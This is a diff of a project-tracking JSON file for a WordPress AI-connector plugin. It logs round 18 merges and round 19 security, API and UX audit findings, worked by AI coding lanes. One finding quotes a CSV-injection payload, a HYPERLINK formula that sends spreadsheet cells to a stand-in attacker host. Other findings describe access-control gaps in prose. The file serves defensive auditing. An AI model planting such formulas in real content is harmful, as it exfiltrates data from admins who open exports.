@@ -1,7 +1,7 @@
 {
-  "headline": "AI Site Connector: round 18 running (8 fix lanes, 17 items)",
-  "updated": "2026-12-21 15:06 MST",
-  "state": "Round 18 running on v0.29.0 (release 658bc4c). Audit done (4 lanes): 16 new findings plus R18-01, 17 items, no P1 findings, 5 P2 and 12 P3, all starred round 18 and running in 8 fix lanes (asc18-guard, asc18-export, asc18-mcp, asc18-openapi, asc18-media, asc18-wizard, asc18-killswitch, asc18-adminui), each with a Codex review. R18-AUDIT done; no release requested yet. R15-03 (review-gate pipeline bug, external tool) and DX-01 stay proposed. Q3, Q4, Q6, Q9 DECIDED by Tyler 2026-12-16.",
+  "headline": "AI Site Connector: round 18 done, v0.30.0 released; round 19 running (5 lanes, 11 items)",
+  "updated": "2026-12-21 17:55 MST",
+  "state": "Round 18 done and v0.30.0 released (release 9ef01f7, PR #391, tag v0.30.0). Round 19 running on v0.30.0: audit done (4 lanes), 10 new findings plus R18UX-05 (skipped in round 18), 11 items, no P1 findings, 2 P2 and 9 P3, all starred round 19 and running in 5 fix lanes (asc19-creds, asc19-cli, asc19-api, asc19-admin, asc19-qa). R19-AUDIT done; no v0.31.0 release requested yet. R15-03 (review-gate pipeline bug, external tool) and DX-01 stay proposed. Q3, Q4, Q6, Q9 DECIDED by Tyler 2026-12-16.",
   "lanes": [
     {
       "id": "asc2-mcptools",
@@ -784,55 +784,118 @@
       "id": "asc18-guard",
       "what": "Round 18: R18-01, R18QA-01, R18QA-02. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #388 merged"
     },
     {
       "id": "asc18-export",
       "what": "Round 18: R18SEC-01, R18API-01. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #389 merged"
     },
     {
       "id": "asc18-mcp",
       "what": "Round 18: R18API-02, R18QA-04. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #385 merged"
     },
     {
       "id": "asc18-openapi",
       "what": "Round 18: R18API-03, R18QA-03. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #383 merged"
     },
     {
       "id": "asc18-media",
       "what": "Round 18: R18SEC-03. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #384 merged"
     },
     {
       "id": "asc18-wizard",
       "what": "Round 18: R18SEC-02, R18UX-06. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #390 merged"
     },
     {
       "id": "asc18-killswitch",
       "what": "Round 18: R18UX-01, R18UX-02. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
-      "status": "running",
-      "result": ""
+      "status": "done",
+      "result": "PR #387 merged"
     },
     {
       "id": "asc18-adminui",
       "what": "Round 18: R18UX-03, R18UX-04, R18UX-05. Model: opus. Codex CLI second-opinion review before PR.",
       "account": "Claude worker (cli-subagents picker) + Codex review",
+      "status": "done",
+      "result": "PR #386 merged; R18UX-05 skipped"
+    },
+    {
+      "id": "asc19-audit-sec",
+      "what": "Round 19 audit (read-only): security review of v0.30.0",
+      "account": "Claude worker (cli-subagents picker)",
+      "status": "done",
+      "result": ""
+    },
+    {
+      "id": "asc19-audit-api",
+      "what": "Round 19 audit (read-only): API/MCP review of v0.30.0",
+      "account": "Claude worker (cli-subagents picker)",
+      "status": "done",
+      "result": ""
+    },
+    {
+      "id": "asc19-audit-ux",
+      "what": "Round 19 audit (read-only): admin UX/a11y review of v0.30.0",
+      "account": "Claude worker (cli-subagents picker)",
+      "status": "done",
+      "result": ""
+    },
+    {
+      "id": "asc19-audit-qa",
+      "what": "Round 19 audit (read-only): QA/compat review of v0.30.0",
+      "account": "Claude worker (cli-subagents picker)",
+      "status": "done",
+      "result": ""
+    },
+    {
+      "id": "asc19-creds",
+      "what": "Round 19: R19UX-01, R19UX-02, R18UX-05. Model: opus. Codex CLI second-opinion review before PR.",
+      "account": "Claude worker (cli-subagents picker) + Codex review",
+      "status": "running",
+      "result": ""
+    },
+    {
+      "id": "asc19-cli",
+      "what": "Round 19: R19SEC-01, R19API-01. Model: opus. Codex CLI second-opinion review before PR.",
+      "account": "Claude worker (cli-subagents picker) + Codex review",
+      "status": "running",
+      "result": ""
+    },
+    {
+      "id": "asc19-api",
+      "what": "Round 19: R19API-02, R19API-03, R19API-04. Model: opus. Codex CLI second-opinion review before PR.",
+      "account": "Claude worker (cli-subagents picker) + Codex review",
+      "status": "running",
+      "result": ""
+    },
+    {
+      "id": "asc19-admin",
+      "what": "Round 19: R19UX-03, R19UX-04. Model: opus. Codex CLI second-opinion review before PR.",
+      "account": "Claude worker (cli-subagents picker) + Codex review",
+      "status": "running",
+      "result": ""
+    },
+    {
+      "id": "asc19-qa",
+      "what": "Round 19: R19QA-01. Model: sonnet.",
+      "account": "Claude worker (cli-subagents picker)",
       "status": "running",
       "result": ""
     }
@@ -7983,7 +8046,7 @@
       "evidence": "PR #378 body",
       "why": "On current core nothing resolves the REST user before rest_application_password_check_errors (priority 90), so the guard's own error codes are lost. The request is still refused; this is a diagnostics gap, not a security hole.",
       "fix": "Have the guard resolve the user early itself, then drop tests/multisite/site-guard-shim.php.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "star": true,
       "star_round": 18,
@@ -7999,7 +8062,7 @@
       "evidence": "includes/class-export.php:371-399 page_content() checks only get_post() + current_user_can('edit_post') and returns title, slug, author_id and full post_content for any post type. Reached by GET /export/page/<id> (includes/rest/class-rest-export.php:139-150, auth_edit_posts), the MCP resource wp://post/{id} and wp_export_page (class-rest-controller.php:590-595), and WP-CLI (trait-cli-tool-commands.php:297). includes/class-integrations.php:63-74 acf_fields() has the same edit_post-only check. Sibling readers apply AI_Site_Connector_Content_Inventory::allowed_post_types() (recent_changes at class-export.php:299, SEC2-12; link scanner at class-link-scanner.php:91) or writable_post_types() (class-content-update.php:447). Core's user_request type (show_ui false, capability_type post, so map_meta_cap gives edit_post to edit_others_posts) stores the requester's email in post_title.",
       "why": "An editor-level or AI-operator credential with read/export on can walk IDs and read privacy-request emails, plus other hidden plugin post types that the inventory deliberately excludes.",
       "fix": "Refuse ids whose post_type is not in Content_Inventory::allowed_post_types(), using the same 400/404 as an unknown id, in page_content() and acf_fields(), and add an integration test with a user_request post.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 156,
       "star": true,
@@ -8016,7 +8079,7 @@
       "evidence": "includes/admin/class-admin-wizard.php:21-25 handle_create_user() checks only current_user_can('manage_options') plus a nonce, then calls AI_Site_Connector_User_Manager::create_user() (includes/class-user-manager.php:38-87). create_user() calls wp_insert_user() with roles administrator, editor or ai_site_operator (allowed_roles() :16-25) and never checks create_users. On multisite, core maps create_users to do_not_allow for non-super-admins unless the network enables add_new_users, so this handler bypasses network policy. The plugin already treats subsite admins as a separate trust level elsewhere (class-application-passwords.php:78-99 site_admin_may_manage_operator()). No backlog item covers it: progress.json mentions create_user only in the shared-nonce item.",
       "why": "A site administrator on a network that forbids it can mint new global user accounts, including Administrator on their site, which then exist network-wide.",
       "fix": "Require current_user_can('create_users') in handle_create_user() (and in create_user() for non-CLI callers), and hide the wizard's create form when it is missing.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 157,
       "star": true,
@@ -8033,7 +8096,7 @@
       "evidence": "includes/class-media.php:319-324 insert_file() calls set_post_thumbnail(post_id, attachment) whenever set_featured_image is true, after only check_parent()'s edit_post check (:252-263) and the route's upload_media permission. The sibling option seo_social_image at :326-333 additionally calls Permissions::require_permission(TOOL_UPDATE_SEO). Changing featured_image through wp_update_content requires update_content and is snapshotted for rollback (class-content-update.php FIELDS 'featured_image', read_field :1196-1199); the media path writes _thumbnail_id with neither the switch nor a snapshot. Applies to wp_upload_media and the inline upload (class-rest-controller.php:430-483).",
       "why": "An admin who enables only upload_media, with update_content left off, still lets the agent replace the featured image of any editable published post, and that change cannot be rolled back.",
       "fix": "Gate set_featured_image on require_permission(TOOL_UPDATE_CONTENT) as seo_social_image does for TOOL_UPDATE_SEO (warning, not hard failure), and record the previous thumbnail id in the audit meta so it can be restored.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 158,
       "star": true,
@@ -8050,7 +8113,7 @@
       "evidence": "includes/class-export.php:320-332 only adds the date_query when strtotime($args['since']) !== false; on false the filter is dropped without an error, and :358 still returns 'since' => (string) $args['since'] in the result. The same service backs REST GET /export/recent-changes (includes/rest/class-rest-export.php:178-190, 'since' declared as a bare string at :47), MCP wp_recent_changes (catalog route) and `wp ai-connector recent-changes` (includes/class-wp-cli.php:2256-2272, which prints since=<value> in the table footer). By contrast, the content inventory rejects a bad date (includes/class-content-inventory.php:274-277, Params::invalid) and so does the audit log (includes/class-audit-log.php:873-879, asc_audit_bad_time 400).",
       "why": "An agent or operator asking what changed since a mistyped or unsupported date gets the newest changes across the whole site, and the reply claims that since filter was applied, so diffs and 'what did the AI change' answers are silently wrong.",
       "fix": "Return a 400 rest_invalid_param (param: since) when since is non-empty and strtotime() fails, matching the content inventory, and add a REST/MCP/CLI test for it.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 159,
       "star": true,
@@ -8067,7 +8130,7 @@
       "evidence": "includes/class-mcp-server.php:1862-1877 audit_target() returns array('post', (int) $args['id' | 'post_id']) before it looks at the result, and handle_tool_call() writes that to the mcp_tool_called row (:1791-1805). wp_delete_redirect's 'id' is a redirect id (includes/class-rest-controller.php:1270-1281), so deleting redirect 12 is logged as target post#12 (shown that way in includes/admin/class-admin-audit.php:864-865 and exported in CSV). wp_upload_media / wp_upload_media_inline take post_id as the parent post to attach to (class-rest-controller.php:429, :468), so the row records the parent post and never reaches the content['attachment_id'] branch (:1868-1871). The docblock (:1853-1857) says created ids are recorded for wp_upload_media.",
       "why": "The audit trail names the wrong object: a redirect deletion shows up against an unrelated post, and media uploads into a post lose the id of the attachment that was created.",
       "fix": "Decide the target per tool: prefer a created id from the result (attachment_id, id for creates), and only map id/post_id to 'post' for tools whose argument really is a post id (or give each tool definition an audit_target hint).",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 160,
       "star": true,
@@ -8084,7 +8147,7 @@
       "evidence": "includes/class-openapi.php:419-422 runs describe_mcp() only for POST; GET and DELETE /mcp go through responses(null) (:604-615), which advertises '200: OK' plus the shared errors, while the handler always returns 405 with Allow: POST (includes/class-mcp-server.php:219-246). describe_mcp() (:520-535) documents the 200 reply as application/json only, but AI_Site_Connector_MCP_List_Changed::serve() (includes/mcp/class-mcp-list-changed.php:268-289) answers the same request with Content-Type text/event-stream whenever a list_changed notification is pending (FEAT-30).",
       "why": "Generated clients and contract tests that trust the spec expect a 200 from GET/DELETE /mcp and a JSON body from POST, so they break on the documented 405 and on the event-stream reply.",
       "fix": "In describe_mcp() add a text/event-stream alternative to the POST 200 response, and give the GET/DELETE /mcp operations a 405 response (with an Allow header) instead of 200.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 161,
       "star": true,
@@ -8101,7 +8164,7 @@
       "evidence": "Only WP-CLI can turn the switch on or off (includes/class-wp-cli.php:1405,1427 call set_disabled), and no admin renderer reads Permissions::is_disabled(): rg finds no hit under includes/admin, class-admin-page.php or class-onboarding.php. Connection Test lists 'Read-only mode' (includes/admin/class-admin-connection.php:244-249) but has no row for the switch. Its tool table (:318-322) uses tool_permitted(), which goes through Permissions::can(), and can() returns false while disabled (includes/class-permissions.php:300-303). So every tool shows a red 'Denied' badge and nothing says why. Overview's connectivity checks (includes/admin/class-admin-overview.php:34-48) stay green, and the Diagnostics report sent to support has read_only_mode but no disabled flag (includes/class-diagnostics.php:115). The Permissions tab text mentions 'the disable switch' and 'while the connector is disabled' (includes/admin/class-admin-permissions.php:43-44) but has no control for it and does not show its state.",
       "why": "An admin whose AI tool suddenly gets 503s sees healthy checks and 'Denied' badges with no cause, and cannot tell from the UI that someone ran `wp ai-site-connector disable`.",
       "fix": "Show the switch state: an error notice on every tab plus rows on Overview and Connection Test while it is on. Add a 'disabled' field to the Diagnostics report, and say on the Permissions tab that the switch is toggled with WP-CLI (or add an audited admin toggle).",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 162,
       "star": true,
@@ -8118,7 +8181,7 @@
       "evidence": "includes/admin/class-admin-permissions.php:28 reads: 'WP capability checks still apply on top \u2014 disabling a tool here cannot grant access, only deny it.' Disabling never grants anything. The point is that enabling a switch cannot grant more than the WordPress capability allows (see the save logic at includes/class-permissions.php:1128-1150 and the capability check in can()).",
       "why": "This is the main sentence explaining the permission model on the tab where admins decide what an AI may do, and as written it makes no sense.",
       "fix": "Reword it, e.g. 'Turning a tool on here cannot grant more than the user's WordPress capabilities allow; turning it off always denies it.'",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 163,
       "star": true,
@@ -8135,7 +8198,7 @@
       "evidence": "includes/admin/class-admin-audit.php:980 computes $filter_override by running apply_filters('ai_site_connector_log_retention_days') on $retention_days, which retention_days() has already filtered (includes/class-audit-log.php:43-55). A filter that transforms its input therefore runs twice, and a stored value of 0 or less (retention_days() swaps in DEFAULT) counts as 'locked'. When locked, :986 still shows the raw option value in an enabled number input, while the sentence at :955 shows the effective $retention_days. Only the Save button is disabled (:988).",
       "why": "The card can say 'older than 30 days' next to an editable '90' that cannot be saved, and the lock can trigger wrongly, so the admin cannot fix a bad stored value.",
       "fix": "Compare the stored option (validated like retention_days()) with the effective $retention_days without re-running the filter. When locked, disable the input and show the effective value.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 164,
       "star": true,
@@ -8152,7 +8215,7 @@
       "evidence": "Partly reopens R5UX-14. The only live region, #asc-try-it-meta (role=status), sits inside #asc-try-it-result, which is rendered hidden (includes/admin/class-admin-api.php:94-97). tryIt() sets wrap.hidden = false and then writes meta.textContent in the same synchronous block (assets/admin.js:349-350). A live region that enters the accessibility tree in the same update as its text is usually not announced, so the first 'running\u2026' status is silent. The final result then depends only on finish() focusing the region (:391), which announces its name ('Response') rather than the status line.",
       "why": "Screen-reader users get no confirmation that their first Try it, which may be a real write, has started, and may not hear its HTTP result.",
       "fix": "Keep the role=status element permanently in the DOM outside the hidden wrapper, or unhide the wrapper on load or in a tick before writing, and point the region at the meta line with aria-describedby.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 165,
       "star": true,
@@ -8170,11 +8233,11 @@
       "why": "When, for example, Wordfence blocks Application Passwords, every Rotate button is a trap: confirm dialog, reload, error. The disabled Generate button next to it shows the page already knows.",
       "fix": "Disable Rotate whenever generation is off ($generate_off), and make the blocked note give the actual reason (HTTP or Application Passwords unavailable).",
       "status": "running",
-      "round": 18,
+      "round": 19,
       "rank": 166,
       "star": true,
-      "star_round": 18,
-      "lane": "asc18-adminui"
+      "star_round": 19,
+      "lane": "asc19-creds"
     },
     {
       "id": "R18UX-06",
@@ -8186,7 +8249,7 @@
       "evidence": "includes/admin/class-admin-wizard.php:70-73: a WP_Error from create_user() ('invalid_email' or 'email_exists', includes/class-user-manager.php:58,72) only becomes a page flash. On reload the Username field gets aria-invalid and an inline message through username_help() (:116-140, :165-166). The Email input (:170) never gets aria-invalid, and #ai_email_help keeps its generic text.",
       "why": "The username error is attached to its field but the email error isn't, so screen-reader and keyboard users have to match a flash at the top of the page to the field below (WCAG 3.3.1).",
       "fix": "Keep the error code in Form_State and, for invalid_email or email_exists, set aria-invalid on #ai_email and put the error text first in #ai_email_help, as username_help() does.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 167,
       "star": true,
@@ -8203,7 +8266,7 @@
       "evidence": "The 0.29.0 security fix R17SEC-01 is ai_site_connector_site_guard_pre_dispatch() at mu-plugin/site-guard.php:309-347. Only WP_Mock tests cover it: tests/phpunit/test-site-guard-limits.php:187-204 and :211-228 call the callback directly with get_current_user_id and rest_convert_error_to_response mocked. The real-WordPress guard step in tests/runtime-smoke.sh:771-842 deactivates the connector but only sends GET /wp-json/wp/v2/users/me (expect_guard at :815-818). It never POSTs to /wp/v2/users/me/application-passwords, never sets password/email/roles, and never goes through /batch/v1, even though $APP_PASSWORD is an AI credential (app_id ai-site-connector) that the guard must refuse there. tests/multisite/site-guard.sh, tests/zip-upgrade-smoke.sh and tests/integration have no hits for application-passwords or rest_forbidden_app_password_auth either. The integration tests that do (test-security-r14sec/r15sec) run with the connector active, so they test the connector's own check, not the guard.",
       "why": "The refusal relies on core running wp_authenticate_application_password_errors before rest_pre_dispatch, on get_current_user_id() matching the stored user, and on the batch path turning the refusal into a 403. None of this has run in CI, so a regression would bring back the unrestricted-password minting hole without anyone noticing.",
       "fix": "In the runtime-smoke guard step (and in tests/multisite/site-guard.sh on a subsite without the connector), while the connector is deactivated, send the AI password to POST /wp/v2/users/me/application-passwords, POST /wp/v2/users/me with an email, and the same request wrapped in /batch/v1. Expect 403 rest_forbidden_app_password_auth each time. Check that an unrestricted human password still gets 201/200.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 168,
       "star": true,
@@ -8220,7 +8283,7 @@
       "evidence": "mu-plugin/site-guard.php:341-344 says itself that a /batch/v1 sub-request does not convert a WP_Error from rest_pre_dispatch, then falls back to returning the bare $error when rest_convert_error_to_response() is missing. That function arrived in WordPress 5.7, and the plugin header says 'Requires at least: 5.6'. The connector covers this case in includes/class-permissions.php:253-270 (error_to_rest_response on rest_post_dispatch, with a hand-built envelope 'WordPress 5.6 has no public converter'). The guard runs only where that class is not loaded, so nothing converts the error. On 5.6, serve_batch_request_v1() passes rest_ensure_response(WP_Error) to envelope_response(), which calls ->get_data()/->get_status() on a WP_Error and fails with a PHP fatal error (500). The CHANGELOG 0.29.0 entry ('/batch/v1 refuses with 403 too') does not limit that claim to 5.7+. No test covers the fallback branch: test-site-guard-limits.php:211 always mocks the converter. The WP 5.6 compat CI job (ci.yml matrix wp '5.6') runs runtime-smoke, but runtime-smoke never sends a batch request.",
       "why": "On the minimum supported WordPress the request is still refused, but as a fatal error with a PHP error-log entry and a broken batch response instead of a 403. That is a crash on a supported version and contradicts the release notes.",
       "fix": "In the guard, when rest_convert_error_to_response() is missing, build the WP_REST_Response the same way class-permissions.php:260-269 does (status from the error data, {code,message,data} body). Add a unit test for the no-converter branch, and run the batch check from R18QA-01 in the WP 5.6 compat job too.",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 169,
       "star": true,
@@ -8237,7 +8300,7 @@
       "evidence": "split_glued_rest_query() is hooked to the 'request' filter (includes/class-openapi.php:34, :61-81). It works only if core applies 'request' before parse_request/rest_api_loaded reads $wp->query_vars['rest_route'], and only if WP_REST_Server::serve_request() reads the recovered params from $_GET. The only test is tests/phpunit/test-plain-permalinks-r17api01.php (WP_Mock, calls the callback directly). No test in tests/runtime-smoke.sh or tests/integration requests ?rest_route=/ai-site-connector/v1/...?limit=N. The only rest_route request in runtime-smoke is the MCP POST at :538. Separately, split_rest_route() checks the namespace with a case-sensitive strpos (class-openapi.php:118-120). Core matches routes case-insensitively, and runtime-smoke.sh:538 relies on that with /AI-Site-Connector/v1/mcp. So ?rest_route=/AI-Site-Connector/v1/media/audit?limit=5 is not split and still returns rest_no_route.",
       "why": "The fix depends on core hook order and superglobals, which the mocks do not exercise, and the namespace check treats routes differently from core.",
       "fix": "Add a runtime-smoke curl to $WP_URL/?rest_route=/ai-site-connector/v1/<GET route with a limit param>?limit=1 that expects 200 with the limit applied. Make the prefix check case-insensitive (stripos or strtolower on both sides).",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 170,
       "star": true,
@@ -8254,12 +8317,182 @@
       "evidence": "R17API-02 added 'definitions' => self::definitions_signature() to AI_Site_Connector_MCP_List_Changed::state() (includes/mcp/class-mcp-list-changed.php:106, :117-127). observe() calls fingerprint() at :195 on every MCP request with an id, including ping and tools/call (class-mcp-server.php:433 for batches, :518 for single messages). list_signature() (class-mcp-server.php:920-945) builds tool_definitions() each time: core_tools, MCP read-tool definitions and the full REST_Controller::tools_catalog() with input schemas and get_post_stati() enums. It also builds post_type_routes(), writable_post_type_routes() and resource_definitions(), then wp_json_encode()s and md5()s the result. Nothing is memoized (the only static cache in class-mcp-server.php/class-rest-controller.php is $route_memo at class-rest-controller.php:1673). A tools/call then builds tool_definitions() again to dispatch.",
       "why": "Before 0.29.0 this hot path cost one option and meta read per request. Now every agent call, including pings, pays for a full catalog build and JSON encode, and that cost grows with each new tool and REST post type.",
       "fix": "Memoize list_signature() (or tool_definitions()) for the request, or cache the definitions hash in a transient keyed by AI_SITE_CONNECTOR_VERSION plus the registered post type and status names. Add a unit test that tool_definitions() runs at most once per handle_request().",
-      "status": "running",
+      "status": "merged",
       "round": 18,
       "rank": 171,
       "star": true,
       "star_round": 18,
       "lane": "asc18-mcp"
+    },
+    {
+      "id": "R19SEC-01",
+      "title": "WP-CLI --format=csv output is not formula-neutralized (CSV injection from post/link/media text)",
+      "category": "security",
+      "severity": "P3",
+      "effort": "S",
+      "value": 3,
+      "evidence": "includes/class-wp-cli.php:727-735 (audit-log), 1040-1071 (media-audit: filename), 1204-1261 (broken-links: url, link_text from post content), 2251-2270 (recent-changes: title), 818-841 (terms: name), 663-671 (redirects: source/target) all accept --format=csv and pass rows straight to \\WP_CLI\\Utils\\format_items('csv', ...). Docblocks advertise '> media-audit.csv', '> broken-links.csv', '> redirects.csv'. The plugin already treats this as a threat elsewhere: AI_Site_Connector_Audit_Log::csv_cell() (class-audit-log.php:829-830) for the admin audit CSV and AI_Site_Connector_Content_Inventory::csv_line() (class-content-inventory.php:476-487), which the inventory CLI uses at class-wp-cli.php:983-984. The other CSV commands skip it.",
+      "why": "A Contributor or AI-operator credential can set a post title or link text such as =HYPERLINK(\"https://evil/?\"&A1,\"x\") that runs as a formula when an admin opens the CLI export in a spreadsheet, the same injection the admin CSV paths already block.",
+      "fix": "Make the inventory csv_line() neutralizer a shared public helper and, when the format is csv, map every string cell of these commands through it before format_items (or print rows with that helper, as the inventory command does).",
+      "status": "running",
+      "round": 19,
+      "rank": 172,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-cli"
+    },
+    {
+      "id": "R19API-01",
+      "title": "CLI list-block-parts has no --page: R5API-18 paging never reached WP-CLI, capped at 100/type",
+      "category": "api",
+      "severity": "P3",
+      "effort": "S",
+      "value": 3,
+      "evidence": "includes/mcp/class-mcp-read-tools.php:211,221 wp_list_block_parts declares page (per type) and :1059,:1113 returns truncated/next_page after MAX_PARTS_PER_TYPE=100 (:44). includes/cli/trait-cli-tool-commands.php:550-552 list_block_parts passes flag_params( $assoc, array( 'type', 'search', 'include_content' ) ) only, and its OPTIONS docblock has no --page. The CLI prints next_page: 2 but nothing can request it. R5API-11 (CLI for MCP read tools, round 10) came before R5API-18 (page added, round 11, PR 312), so the CLI was never updated. list-comments/list-users (:489,:522) also skip the MCP tools' offset/limit aliases.",
+      "why": "Sites with more than 100 synced patterns, templates or template parts get a partial list from WP-CLI with no way to page further, which breaks REST/MCP/CLI parity (incomplete R5API-18 / R5API-11).",
+      "fix": "Add [--page=<n>] to list-block-parts (and 'page' to its flag_params list, typed integer by field_type) plus --offset/--limit on list-comments/list-users, and cover them in the surface-parity test.",
+      "status": "running",
+      "round": 19,
+      "rank": 173,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-cli"
+    },
+    {
+      "id": "R19API-02",
+      "title": "OpenAPI omits 409/413/422 that routes return (edit conflicts, upload size, idempotency)",
+      "category": "api",
+      "severity": "P3",
+      "effort": "S",
+      "value": 3,
+      "evidence": "includes/class-openapi.php:328-335 ERROR_RESPONSES and :644-655 responses() give every operation exactly 400/401/403/404/429/503. Routes really return 409: class-content-update.php:123 asc_conflict (expected_modified_gmt), :248,:253,:511,:621,:744; class-block-edit.php:134; class-content-batch.php:267 asc_plan_changed; class-idempotency.php:108 (key in flight). They return 422 at class-idempotency.php:206 (key reused with different args) and 413 at class-media.php:217,:238 and class-url-guard.php:652 (max_bytes).",
+      "why": "Clients generated from the spec, and agents reading it, don't model the optimistic-concurrency conflict or the idempotency/size refusals, so the 'someone else edited this, re-read and retry' signal shows up as an undocumented error.",
+      "fix": "Add Conflict (409), PayloadTooLarge (413) and UnprocessableEntity (422) shared responses and attach them to the operations that can emit them (content update/batch/block edit/rollback, media upload/sideload), then bump SPEC_REVISION.",
+      "status": "running",
+      "round": 19,
+      "rank": 174,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-api"
+    },
+    {
+      "id": "R19API-03",
+      "title": "Discovery and GET /tools still advertise MCP when AI_SITE_CONNECTOR_MCP_DISABLE is set",
+      "category": "api",
+      "severity": "P3",
+      "effort": "S",
+      "value": 2,
+      "evidence": "includes/class-mcp-server.php:200-202 skips registering /mcp when AI_SITE_CONNECTOR_MCP_DISABLE is true. includes/class-discovery.php:247-275 build_payload() still always emits mcp.http, protocol_version and protocol_versions. includes/rest/class-rest-read.php:162-170 still sets surface 'both' and mcp_tool on every catalog tool, while mcp_only_tools() (:190) does check the constant and returns nothing. Nothing else in includes/ checks the constant for these documents.",
+      "why": "Auto-configuring clients read /.well-known/ai-site-connector.json or GET /tools, connect to an MCP URL that answers 404 rest_no_route, and the tools catalog contradicts itself about which surfaces exist.",
+      "fix": "When the constant is set, set discovery mcp to null (or add enabled:false), and have route_tools_list leave out mcp_tool and report surface 'rest' for catalog tools.",
+      "status": "running",
+      "round": 19,
+      "rank": 175,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-api"
+    },
+    {
+      "id": "R19API-04",
+      "title": "Paging aliases and pagination block skipped on mixed-case routes (R18QA-03 fixed OpenAPI only)",
+      "category": "api",
+      "severity": "P3",
+      "effort": "S",
+      "value": 2,
+      "evidence": "includes/class-paging.php:258-261 ours() uses case-sensitive strpos(route, '/ai-site-connector/v1/'), so apply_aliases() and add_block() do nothing for /AI-Site-Connector/v1/media/audit?per_page=5. WordPress matches routes with @i, and tests/runtime-smoke.sh relies on the mixed-case path. The request is dispatched, per_page is validated, but limit keeps its default and no pagination block is added. class-errors.php:244 and class-request-id.php:136 already use stripos. class-rest-controller.php:188,199 (maybe_stamp_last_request) has the same case-sensitive check, so successful mixed-case calls never update last_successful_request.",
+      "why": "A client using the mixed-case path that core accepts silently gets a different page size and response shape than documented, and the Connection Test reports no recent request.",
+      "fix": "Use stripos (or strtolower on both sides) in Paging::ours() and in maybe_stamp_last_request's prefix and /mcp checks, and add a unit case with a mixed-case route.",
+      "status": "running",
+      "round": 19,
+      "rank": 176,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-api"
+    },
+    {
+      "id": "R19UX-01",
+      "title": "Rotate on an expired password mints a new password that is already expired",
+      "category": "ux",
+      "severity": "P2",
+      "effort": "S",
+      "value": 4,
+      "evidence": "includes/admin/class-admin-app-passwords.php:1117-1125 marks a row 'Expired', but its Rotate form (:1131-1137) stays enabled unless the site is on plain HTTP. The confirm text (:1180) says the new password gets 'the same scopes/IP/expiry'. AI_Site_Connector_Application_Passwords::rotate() (includes/class-application-passwords.php:237-258) copies the old extras, including the past expires_at, onto the new UUID. Every request with it is then refused by the expiry check (includes/class-permissions.php:780, App_Password_Meta::is_expired() :724-726), and the next daily sweep revokes it (includes/class-app-password-meta.php:494-510). Generate deliberately refuses a past expiry 'without creating an unusable credential' (class-admin-app-passwords.php:30-33, parse_expires_input() :704-706); Rotate bypasses that check.",
+      "why": "An admin who rotates an expired credential to restore access gets a one-time connection pack that never works and is deleted by the next sweep, with only a failed pre-flight badge as a hint.",
+      "fix": "Have rotate() refuse an expired password (or require a new expiry), or drop the past expires_at when minting; disable Rotate on Expired rows with an aria-describedby note pointing to Generate; add a unit test.",
+      "status": "running",
+      "round": 19,
+      "rank": 177,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-creds"
+    },
+    {
+      "id": "R19UX-02",
+      "title": "Generate form errors (expiry, IP allowlist, sites, scopes) appear only as a page flash",
+      "category": "ux",
+      "severity": "P2",
+      "effort": "M",
+      "value": 3,
+      "evidence": "includes/admin/class-admin-app-passwords.php:55-69: a WP_Error from parse_expires_input ('invalid_expires', :702-706), parse_ip_allowlist_input (:615+), parse_site_allowlist_input (:639+), parse_scopes_input or create_for_user goes to refuse() (:126-131). refuse() keeps the input but not the error code and only posts a flash at the top of the page. On reload, #ai_expires_at (:944), #ai_ip_allowlist (:955) and #ai_site_allowlist (:961) are refilled with the rejected value but have no aria-invalid and no inline error text in their descriptions. R18UX-06 fixed the same gap for the Setup Wizard Email field only.",
+      "why": "Screen-reader and keyboard users land back on a long form refilled with a bad value and are not told which of several fields was rejected (WCAG 3.3.1).",
+      "fix": "Keep the error code in the Generate Form_State, as the wizard does, and map it to its field: set aria-invalid and put the error first in that field's aria-describedby text (add a description id for the expiry field, which has none).",
+      "status": "running",
+      "round": 19,
+      "rank": 178,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-creds"
+    },
+    {
+      "id": "R19UX-03",
+      "title": "Update check failures show only a raw error code; the message and retry time are dropped",
+      "category": "ux",
+      "severity": "P3",
+      "effort": "S",
+      "value": 3,
